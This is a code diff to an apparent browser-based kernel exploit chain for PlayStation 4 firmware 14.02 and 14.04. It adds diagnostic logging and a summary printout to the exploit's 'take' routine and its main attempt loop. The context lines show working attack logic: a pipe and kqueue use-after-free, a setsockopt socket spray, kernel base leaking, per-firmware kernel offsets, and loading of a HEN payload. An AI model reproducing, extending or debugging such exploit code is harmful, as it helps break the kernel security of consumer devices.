@@ -317,6 +317,7 @@ function shooter(gad) {
 
   s.take = function (build, room) {
     this.why = null;
+    STATE.take = { why: null, r: null, sprayed: 0 };
 
     
     say("    [take] step 1: pipe() ...");
@@ -341,6 +342,7 @@ function shooter(gad) {
       pipeR = pipeBuf.dv.getInt32(0, true);
       pipeW = pipeBuf.dv.getInt32(4, true);
       say("    [take] step 1: " + pipeApi + " rv=0 read=" + pipeR + " write=" + pipeW);
+      STATE.take.pipe = pipeApi + " read=" + pipeR + " write=" + pipeW;
       this.devs.push(pipeR);
       if (pipeW >= 0) this.devs.push(pipeW);
       seedFd = pipeR;
@@ -358,6 +360,7 @@ function shooter(gad) {
     say("    [take] step 2: dup read-end for doomed ...");
     let doomed = sc(S.dup, pipeR).i32;
     say("    [take] step 2: doomed fd=" + doomed);
+    STATE.take.doomed = doomed;
     if (doomed < 0) {
       this.why = "dup failed errno=" + host().errno();
       return null;
@@ -373,6 +376,7 @@ function shooter(gad) {
     say("    [take] step 3: kqueue ...");
     const q = sc(S.kqueue).i32;
     say("    [take] step 3: kqueue fd=" + q);
+    STATE.take.q = q;
     if (q < 0) {
       this.why = "kqueue() failed errno=" + host().errno();
       return null;
@@ -391,9 +395,11 @@ function shooter(gad) {
     say("    [take] step 4: kevent arm ...");
     const armed = arm();
     say("    [take] step 4: armed rv=" + armed);
+    STATE.take.armed = armed;
     if (armed !== 0) {
       this.why = "kevent would not arm, rv=" + armed
                  + " errno " + host().errno();
+      STATE.take.why = this.why;
       return null;
     }
     say("    [take] all guards passed, proceeding to spray");
@@ -444,7 +450,9 @@ function shooter(gad) {
     }
     if (socks.length) {
       const sopt = sc(S.setsockopt, socks[0], 41, 51, body.at, TUNE.object).i32;
-      say("    setsockopt probe rv=" + sopt + " errno=" + host().errno());
+      STATE.take.sopt = sopt;
+      STATE.take.soptErrno = host().errno();
+      say("    setsockopt probe rv=" + sopt + " errno=" + STATE.take.soptErrno);
     }
 
     const hh = host();
@@ -494,6 +502,10 @@ function shooter(gad) {
     /* Probe before the spare dups: the first spare would otherwise reuse the
        closed doomed fd and make arm() look healthy again. */
     const r = arm();
+    STATE.take.r = r;
+    STATE.take.sprayed = this.sprayed;
+    STATE.take.window = this.window;
+    STATE.take.batched = this.batched;
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
     say("    window " + this.window.toFixed(2) + " ms for " + socks.length
         + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
@@ -997,11 +1009,15 @@ async function attempt(ctx, opts) {
   STATE.ctx = ctx;
   opts = opts || {};
   STATE.retry = false;
+  STATE.anchor = null;
+  STATE.kbase = null;
+  STATE.take = { why: null, r: null, sprayed: 0 };
   const probeMode = !!(ctx.params && ctx.params.get("payload") === "probe");
   const ua = navigator.userAgent || "";
   const is1402 = /PlayStation\s+4[\/ ]14\.02(?![0-9])/i.test(ua);
   const is1404 = /PlayStation\s+4[\/ ]14\.04(?![0-9])/i.test(ua);
   _is1404 = is1404; 
+  STATE.fw = is1404 ? "14.04" : (is1402 ? "14.02" : "unknown");
   if (is1404) {
     say("Akatsuki KERNEL PORT v3: FW 14.04 path — data-offsets from yxbxO@0c44032, .text patches VERIFIED against kernel-14.04.bin sha256:02a24fef");
     Object.assign(K, K_1404);
@@ -1048,6 +1064,7 @@ async function attempt(ctx, opts) {
       say("DIAG HEN PAYLOAD: FAIL first=0x" + preflightHen[0].toString(16) + " file=" + henBin);
       return false;
     }
+    STATE.hen = preflightHen.length + " B " + henBin;
     say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin + ", fw=" + (is1404 ? "14.04" : "14.02") + ")");
     say("DIAG HEN PAYLOAD: OK " + preflightHen.length + " bytes file=" + henBin + " fw=" + (is1404 ? "14.04" : "14.02"));
   }
@@ -1058,6 +1075,7 @@ async function attempt(ctx, opts) {
     say("DIAG SYSCALL STUBS: FAIL missing=" + missing.join(","));
     return false;
   }
+  STATE.stubsOk = true;
   say("DIAG SYSCALL STUBS: OK all required stubs present");
 
   const pin = pinCore();
@@ -1068,6 +1086,7 @@ async function attempt(ctx, opts) {
     say("  stranger's stack pointer. That is a dead console, not a bad run.");
     return false;
   }
+  STATE.pin = pin.core + " of [" + pin.allowed + "]";
   say("  pinned to core " + pin.core + " of [" + pin.allowed + "]");
 
   {
@@ -1112,6 +1131,8 @@ async function attempt(ctx, opts) {
     say("[preflight] dipsw clone=" + (cloneOk ? "ok" : ("REFUSED errno=" + host().errno()))
         + " rdwr=" + (cloneFd0 < 0 && cloneFd1 >= 0 ? "needed" : "not-needed")
         + " multi-open=" + multiCount + "/4");
+    STATE.dipswOk = cloneOk;
+    STATE.dipswMulti = multiCount;
     say("DIAG DIPSW: " + (cloneOk ? "OK clone ready" : "FAIL errno=" + host().errno()));
     if (!cloneOk) {
       say("[preflight] /dev/dipsw refused -- running device probe to find alternative UAF source");
@@ -1228,6 +1249,8 @@ async function attempt(ctx, opts) {
         + (found ? text(found) : "missed")
         + ((found && voted && same(found, voted)) ? " (both readings agree)" : ""));
     say("DIAG KERNEL BASE: " + (found ? "OK " + text(found) : "FAIL no base leak"));
+    STATE.anchor = found ? text(found) : "missed";
+    STATE.kbase = found ? plus(found, -K.anchor) : null;
     if (!found) {
       if (r === null && shot.sprayed === 0) {
         say("    the shot did not fire -- why: " + (shot.why || "unknown"));
@@ -1241,6 +1264,8 @@ async function attempt(ctx, opts) {
     }
     kbase = plus(found, -K.anchor);
     STATE.base = kbase;
+    STATE.anchor = text(found);
+    STATE.kbase = kbase;
     say("    base " + text(kbase));
   }
 
@@ -1747,15 +1772,45 @@ async function loadPayload(url, vorab, arg) {
   return started;
 }
 
+function diagSummary() {
+  const t = STATE.take || {};
+  say("");
+  say("================ DIAG SUMMARY ================");
+  say("build=29 module=freepipe28");
+  say("fw=" + (STATE.fw || "?") + " hen=" + (STATE.hen || "?"));
+  say("stubs=" + (STATE.stubsOk ? "OK" : "FAIL")
+      + " pin=" + (STATE.pin || "FAIL")
+      + " dipsw=" + (STATE.dipswOk ? "OK" : "FAIL")
+      + " multi=" + (STATE.dipswMulti == null ? "?" : STATE.dipswMulti));
+  say("take=" + (t.pipe || t.why || "?"));
+  say("doomed=" + (t.doomed == null ? "?" : t.doomed)
+      + " q=" + (t.q == null ? "?" : t.q)
+      + " armed=" + (t.armed == null ? "?" : t.armed)
+      + " post=" + (t.r == null ? "?" : t.r));
+  say("setsockopt=" + (t.sopt == null ? "?" : ("rv=" + t.sopt + " errno=" + t.soptErrno))
+      + " sprayed=" + (t.sprayed == null ? "?" : t.sprayed)
+      + " window=" + (t.window == null ? "?" : t.window)
+      + " batch=" + (t.batched == null ? "?" : t.batched));
+  say("anchor=" + (STATE.anchor || "missed")
+      + " base=" + (STATE.kbase ? text(STATE.kbase) : "none"));
+  say("units=" + Object.keys(STATE.units || {}).length
+      + " clones=" + (STATE.clones || 0)
+      + " batch=" + (STATE.batch == null ? "?" : STATE.batch)
+      + " retry=" + (STATE.retry ? "yes" : "no"));
+  say("=============================================");
+  say("");
+}
+
 export async function runAfterglow(ctx, opts) {
   const max = (opts && opts.tries) || 4;
   for (let n = 1; n <= max; n++) {
     const r = await attempt(ctx, opts);
-    if (r) return r;
-    if (!STATE.retry) return false;
-    if (n === max) { say("gave up after " + n + " attempts"); return false; }
+    if (r) { diagSummary(); return r; }
+    if (!STATE.retry) { diagSummary(); return false; }
+    if (n === max) { say("gave up after " + n + " attempts"); diagSummary(); return false; }
     say("attempt " + n + " fell short -- going again");
     await new Promise(function (ok) { setTimeout(ok, 400); });
   }
+  diagSummary();
   return false;
 }
